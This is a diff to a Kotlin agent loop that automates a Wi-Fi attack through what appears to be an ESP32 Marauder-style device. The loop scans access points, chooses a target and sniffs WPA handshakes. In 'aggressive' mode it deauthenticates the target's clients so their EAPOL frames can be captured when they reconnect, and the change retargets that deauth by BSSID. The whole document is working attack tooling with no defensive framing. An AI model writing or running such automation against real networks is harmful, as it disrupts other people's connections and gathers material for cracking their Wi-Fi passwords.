@@ -52,8 +52,6 @@ class Agent(
 
             marauder.scanAps()
             delay(SCAN_MS)
-            marauder.listAps()
-            delay(500)
             marauder.stop()
 
             val target = chooseTarget(marauder.accessPoints.value)
@@ -62,14 +60,12 @@ class Agent(
                 continue
             }
 
-            marauder.select(target.index)
-            marauder.setChannel(target.channel)
             marauder.sniffHandshakes()
 
             if (aggressive) {
-                // Deauth briefly to knock the client off; the sniffer above
-                // catches the EAPOL frames when it reconnects.
-                marauder.deauthSelected()
+                // Deauth the target to knock clients off; the sniffer above
+                // catches the EAPOL frames when they reconnect.
+                marauder.deauth(target.bssid)
                 delay(DEAUTH_MS)
             }
             delay(SNIFF_MS)
